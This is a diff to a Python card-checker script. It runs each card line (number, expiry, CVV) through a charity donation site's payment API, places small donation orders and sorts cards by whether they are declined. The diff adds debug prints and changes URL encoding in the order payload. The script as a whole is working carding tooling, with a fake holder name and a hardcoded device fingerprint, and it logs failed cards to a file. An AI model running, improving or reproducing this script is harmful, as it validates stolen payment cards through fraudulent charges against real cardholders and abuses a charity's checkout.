@@ -72,6 +72,9 @@ def procesar_tarjeta_api(linea_cc):
         )
         tokencart = parse_lr(r1.text, '"intId":-666,"accessToken":"', '"},"')
         tokee4444 = parse_lr(r1.text, '"intId":27,"accessToken":"', '"},"')
+        print(f"[DEBUG r1] status={r1.status_code} | tokencart_ok={bool(tokencart)} | tokee4444_ok={bool(tokee4444)} | len={len(r1.text)}")
+        if not tokencart or not tokee4444:
+            print(f"[DEBUG r1 body] {r1.text[:300]}")
 
         # 2. #GET_TOKEN_FINAL
         r2 = session.post(
@@ -101,6 +104,7 @@ def procesar_tarjeta_api(linea_cc):
             price_verification_token = parse_json_key(r2.json(), "priceVerificationToken") or ""
         except Exception:
             price_verification_token = ""
+        print(f"[DEBUG r2] status={r2.status_code} | price_verification_token_ok={bool(price_verification_token)} | body={r2.text[:200]}")
 
         # 3. #GEN_TOKEN_CC
         payload_r3 = f'{{"cvv":"{ccv}","creditCard":{{"number":"{cc}","expiration":{{"month":{mm},"year":{yyyy}}},"additionalInformation":{{"holderName":"juan perez lopez"}},"billingAddress":{{}}}}}}'
@@ -130,6 +134,7 @@ def procesar_tarjeta_api(linea_cc):
             },
             timeout=20
         )
+        print(f"[DEBUG r3] status={r3.status_code} | body={r3.text[:250]}")
 
         # KEYCHECK tras #GEN_TOKEN_CC
         if '{"message":"Unexpected Payments exception","details":{}}' in r3.text or '{"message":"Could not parse JSON","details":{}}' in r3.text:
@@ -145,6 +150,7 @@ def procesar_tarjeta_api(linea_cc):
             return False, msg_fail
 
         token = parse_lr(r3.text, '{"token":{"token":"', '","')
+        print(f"[DEBUG r3 token] token_ok={bool(token)} | val={token[:20] if token else ''}")
 
         # 4. #idd2 & #get_visitor_id
         idd2 = str(uuid.uuid4())
@@ -161,6 +167,7 @@ def procesar_tarjeta_api(linea_cc):
             visitor_id2 = parse_json_key(r4.json(), "visitorId") or ""
         except Exception:
             visitor_id2 = ""
+        print(f"[DEBUG r4] status={r4.status_code} | visitor_id2_ok={bool(visitor_id2)} | visitor_id2={visitor_id2}")
 
         # 5. #GET_NAME
         r5 = session.get(
@@ -178,6 +185,7 @@ def procesar_tarjeta_api(linea_cc):
             last = parse_json_key(r5_json, "last") or ""
         except Exception:
             first, last = "", ""
+        print(f"[DEBUG r5] status={r5.status_code} | first={first} | last={last}")
 
         # 6. #TOKEN_V2
         payload_r6 = f'{{"details":{{"paymentMethod":"creditCard","billingAddress":{{}},"redirectTarget":"EMBEDDED","installments":1,"card":{{"numberToken":"{token}","securityCodeToken":"{token}","holderName":"edgar lopez","expiryMonth":{mm},"expiryYear":{yyyy}}},"buyerInfo":{{"buyerId":"{visitor_id2}","buyerLanguage":"es"}},"clientInfo":{{"deviceFingerprint":"1fffc3f1c05eca4eb6255ae6ff1d3873"}}}}}}'
@@ -211,6 +219,7 @@ def procesar_tarjeta_api(linea_cc):
             details_id = parse_json_key(r6.json(), "detailsId") or ""
         except Exception:
             details_id = ""
+        print(f"[DEBUG r6] status={r6.status_code} | details_id_ok={bool(details_id)} | details_id={details_id} | body={r6.text[:250]}")
 
         # 7. #CARRO_TOKEN
         payload_r7 = '{"cart":{"settings":{"lockGiftCard":true,"lockCouponCode":true},"source":{"channelType":"OTHER_PLATFORM"}},"catalogItems":[{"catalogReference":{"appId":"333b456e-dd48-4d6b-b32b-9fd48d74e163","catalogItemId":"2c882aa1-c6c2-4e62-b524-c300209c357f","options":{"amount":50,"frequency":"ONE_TIME"}},"quantity":1}]}'
@@ -238,9 +247,10 @@ def procesar_tarjeta_api(linea_cc):
             timeout=20
         )
         carrotok = parse_lr(r7.text, '{"id":"', '","createdDate"')
+        print(f"[DEBUG r7] status={r7.status_code} | carrotok_ok={bool(carrotok)} | carrotok={carrotok} | body={r7.text[:250]}")
 
         # 8. #TESTEAR_CC
-        payload_r8 = f'{{"cartId":"{carrotok}","priceVerificationToken":"{price_verification_token}","paymentToken":"{details_id}","redirectUrls":{{"errorUrl":"https://www.eorg/checkout?checkoutId={carrotok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=error","cancelUrl":"https://www.ecopil.org/checkout?checkoutId={carrotok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%26campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=cancel","successUrl":"https://www.ecopil.org/donation-thank-you-page/?orderid={{orderId}}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f","pendingUrl":"https://www.ecopil.org/donation-thank-you-page/?orderid={{orderId}}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f"}},"savePaymentMethod":false,"delayCapture":false}}'
+        payload_r8 = f'{{"cartId":"{carrotok}","priceVerificationToken":"{price_verification_token}","paymentToken":"{details_id}","redirectUrls":{{"errorUrl":"https://www.eorg/checkout?checkoutId={carrotok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%2526campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=error","cancelUrl":"https://www.ecopil.org/checkout?checkoutId={carrotok}&successUrl=https%3A%2F%2Fwww.ecopil.org%2Fdonation-thank-you-page%2F%3Forderid%3D%7BorderId%7D%2526campaignid%3D2c882aa1-c6c2-4e62-b524-c300209c357f&contentAppId=333b456e-dd48-4d6b-b32b-9fd48d74e163&contentComponentId=da4e05fc-2a03-44f9-aee6-f6398c5a7cb4&disableContinueShopping=true&redirect=cancel","successUrl":"https://www.ecopil.org/donation-thank-you-page/?orderid={{orderId}}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f","pendingUrl":"https://www.ecopil.org/donation-thank-you-page/?orderid={{orderId}}&campaignid=2c882aa1-c6c2-4e62-b524-c300209c357f"}},"savePaymentMethod":false,"delayCapture":false}}'
         r8 = session.post(
             f"https://www.ecopil.org/_api/cart-v2/v2/carts/{carrotok}/place-order",
             data=payload_r8,
@@ -264,6 +274,7 @@ def procesar_tarjeta_api(linea_cc):
             },
             timeout=30
         )
+        print(f"[DEBUG r8] status={r8.status_code} | len={len(r8.text)} | body={r8.text[:400]}")
 
         # Capturas #description y #completed
         description = None
@@ -274,6 +285,7 @@ def procesar_tarjeta_api(linea_cc):
             completed = parse_json_key(r8_json, "completed")
         except Exception:
             pass
+        print(f"[DEBUG r8 parsed] description={description} | completed={completed}")
 
         # KEYCHECK final
         if 'description":"Invalid payment status: DECLINED"' in r8.text:
@@ -298,6 +310,7 @@ def procesar_tarjeta_api(linea_cc):
 
     except Exception as e:
         err_msg = f"Error en petición: {e}"
+        print(f"[DEBUG exception] {err_msg}")
         with open(FAIL_FILE, "a", encoding="utf-8") as f:
             f.write(f"{linea_cc} | {err_msg}\n")
         return False, err_msg
